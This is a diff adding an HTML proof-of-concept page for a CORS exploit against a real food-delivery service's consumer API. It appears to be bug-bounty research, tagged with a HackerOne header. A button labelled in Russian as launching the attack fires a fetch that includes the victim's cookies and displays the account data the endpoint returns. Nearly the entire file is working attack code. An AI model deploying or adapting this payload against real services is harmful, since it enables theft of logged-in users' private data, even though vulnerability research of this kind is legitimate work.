@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS PoC</title>
+</head>
+<body>
+    <h1>Wolt CORS Exploit Test</h1>
+    <button id="startBtn" style="padding: 10px 20px; font-size: 16px; cursor: pointer;">Нажмите, чтобы запустить атаку</button>
+    <pre id="output" style="background: #f4f4f4; padding: 10px; margin-top: 20px;">Ожидание...</pre>
+
+    <script>
+        document.getElementById('startBtn').addEventListener('click', function() {
+            const output = document.getElementById('output');
+            output.textContent = 'Отправка запроса...';
+
+            fetch('https://gatekeeper.wolt.com/v1/consumer', {
+                method: 'GET', 
+                headers: {
+                    'Content-Type': 'application/json',
+                    'X-HackerOne-Research': 'mr_chigur' // Ваш ник на H1
+                },
+                credentials: 'include' // Отправляем куки жертвы
+            })
+            .then(response => {
+                if (!response.ok) {
+                    throw new Error('HTTP ошибка: ' + response.status);
+                }
+                return response.text();
+            })
+            .then(data => {
+                output.textContent = 'УСПЕХ! Данные прочитаны:\n\n' + data;
+            })
+            .catch(error => {
+                output.textContent = 'ОШИБКА: ' + error.message + '\n\nУбедитесь, что вы залогинены в Wolt в этом браузере.';
+            });
+        });
+    </script>
+</body>
+</html>
